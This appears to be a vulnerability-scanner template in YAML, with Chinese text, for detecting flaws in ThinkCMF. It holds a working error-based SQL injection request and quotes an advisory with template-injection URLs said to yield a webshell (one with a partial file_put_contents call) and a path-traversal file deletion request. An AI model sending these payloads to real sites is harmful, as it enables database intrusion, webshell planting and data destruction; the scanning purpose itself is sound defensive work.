@@ -1,0 +1,114 @@
+Id:
+VulnIde: 'vuln-Tss-1138-2'
+Name: 'ThinkCMF漏洞全集和'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/ThinkCMFX/index.php?g=portal&m=article&a=edit_post'
+    Headers: |-
+      Cookie: PHPSESSID=kcg5v82ms3v13o8pgrhh9saj95
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      post[id][0]=bind&post[id][1]=0 and updatexml(1, concat(0x7e,user(),0x7e),1)--+-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# ThinkCMF漏洞全集和
+
+  ...持续收集,欢迎贡献
+
+  前台SQL注入:
+
+  需要普通用户权限，默认可注册
+
+  paylaod:
+
+  POST /ThinkCMFX/index.php?g=portal&m=article&a=edit_post HTTP/1.1
+  Host: localhost
+  Connection: close
+  Cookie: PHPSESSID=kcg5v82ms3v13o8pgrhh9saj95
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 79
+
+  post[id][0]=bind&post[id][1]=0 and updatexml(1, concat(0x7e,user(),0x7e),1)--+-
+
+  还有以下可以测试：
+
+  post:
+  term:123
+  post[post_title]:123
+  post[post_title]:aaa
+  post_title:123
+  post[id][0]:bind
+
+  前台模版注入漏洞-可getshell四处
+
+  # 仅在Windows环境测试
+  # 第一处 
+  http://website/ThinkCMFX/index.php?g=Comment&m=Widget&a=fetch&templateFile=/../public/index&content=
+  &prefix=
+  # 第二处 
+  http://website/ThinkCMFX/index.php?g=Api&m=Plugin&a=fetch&templateFile=/../../../public/index&content=
+  &prefix=
+
+  # 第三处 
+  /index.php?a=fetch&templateFile=public/index&prefix=''&content=
+  file_put_contents('test.php','
+  ')
+
+  # 第四处
+  /index.php?a=fetch&content=
+
+  任意文件删除-只能windows删除
+
+  在用户上传头像处存在任意文件删除漏洞，发送如下数据包后，会删除网站根目录下一个名为 test.txt 的文件。（该漏洞仅能在 Windows 下触发）
+
+  POST /ThinkCMFX/index.php?g=User&m=Profile&a=do_avatar& HTTP/1.1
+  Host: localhost
+  Cookie: PHPSESSID=bggit7phrb1dl99pcb2lagbmq0;
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 27
+
+  imgurl=..\..
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-64548）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1/ThinkCMFX/index.php?g=Asset&m=Ueditor&a=upload&action=uploadfile'
+PocType: yaml
+PocNum: 1
+Hash: ""
